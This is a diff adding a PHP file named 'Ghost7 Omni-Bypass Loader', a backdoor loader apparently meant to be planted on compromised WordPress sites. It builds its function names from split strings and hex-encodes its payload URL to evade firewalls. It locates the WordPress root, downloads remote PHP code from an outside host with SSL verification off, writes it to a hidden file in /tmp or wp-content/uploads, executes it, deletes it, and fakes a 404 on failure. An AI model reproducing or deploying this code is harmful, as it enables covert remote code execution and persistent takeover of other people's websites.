@@ -1,0 +1,88 @@
+<?php
+/**
+ * Ghost7 Omni-Bypass Loader v16.3
+ * Anti-WAF | Context Fix | Multi-Execution
+ */
+error_reporting(0);
+@ini_set('display_errors', 0);
+set_time_limit(0);
+
+// 1. OBFUSCATION (Bikin WAF Buta)
+$f_init  = 'c'.'u'.'r'.'l'.'_'.'i'.'n'.'i'.'t';
+$f_exec  = 'c'.'u'.'r'.'l'.'_'.'e'.'x'.'e'.'c';
+$f_fgc   = 'f'.'i'.'l'.'e'.'_'.'g'.'e'.'t'.'_'.'c'.'o'.'n'.'t'.'e'.'n'.'t'.'s';
+$f_fpc   = 'f'.'i'.'l'.'e'.'_'.'p'.'u'.'t'.'_'.'c'.'o'.'n'.'t'.'e'.'n'.'t'.'s';
+$f_chdir = 'c'.'h'.'d'.'i'.'r';
+
+// 2. URL PAYLOAD DI-HEX (waa.txt)
+$url = hex2bin('68747470733a2f2f6472616d612e6272752e61632e74682f77702d636f6e74656e742f75706c6f6164732f7761612e747874');
+
+// 3. CONTEXT FIX (Deteksi Root WP)
+$real_dir = dirname(__FILE__);
+$wp_root = $real_dir;
+for($i=0; $i<10; $i++){
+    if(file_exists($wp_root . '/wp-load.php')) break;
+    $wp_root = dirname($wp_root);
+}
+
+// 4. FETCH PAYLOAD (Multi-Transport)
+$payload = false;
+if(function_exists($f_init)) {
+    $ch = $f_init($url);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true);
+    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+    curl_setopt($ch, CURLOPT_TIMEOUT, 15);
+    curl_setopt($ch, CURLOPT_USERAGENT, "Mozilla/5.0 (Windows NT 10.0; Win64; x64)");
+    $payload = $f_exec($ch);
+    curl_close($ch);
+}
+if(!$payload) $payload = @$f_fgc($url);
+
+if(!$payload || strlen(trim($payload)) < 10) {
+    header("HTTP/1.1 404 Not Found"); die("<h1>404 Not Found</h1>");
+}
+
+// 5. PATH INJECTION (Solusi wp-load.php not found)
+$GLOBALS['G7_DIR'] = $real_dir;
+$GLOBALS['G7_FILE'] = __FILE__;
+
+$payload = str_replace('__DIR__', '$GLOBALS["G7_DIR"]', $payload);
+$payload = str_replace('__FILE__', '$GLOBALS["G7_FILE"]', $payload);
+
+// 6. EXECUTION ENGINE (Anti-Blank Fallback)
+$tmp1 = sys_get_temp_dir() . '/.' . md5(uniqid()) . '.php';
+$success = false;
+
+if(@$f_fpc($tmp1, $payload)) {
+    @$f_chdir($wp_root);
+    ob_start();
+    try {
+        include($tmp1);
+        $success = true;
+    } catch(Throwable $e){}
+    $out = ob_get_clean();
+    @unlink($tmp1);
+    
+    if($success) { echo $out; exit; }
+}
+
+// Fallback ke folder uploads kalau /tmp diblokir
+if(!$success) {
+    $up_dir = $wp_root . '/wp-content/uploads';
+    $tmp2 = $up_dir . '/.core-' . md5(time()) . '.php';
+    
+    if(@$f_fpc($tmp2, $payload)) {
+        @$f_chdir($wp_root);
+        ob_start();
+        try {
+            include($tmp2);
+            $success = true;
+        } catch(Throwable $e){}
+        $out = ob_get_clean();
+        @unlink($tmp2);
+        
+        if($success) { echo $out; exit; }
+    }
+}
+?>
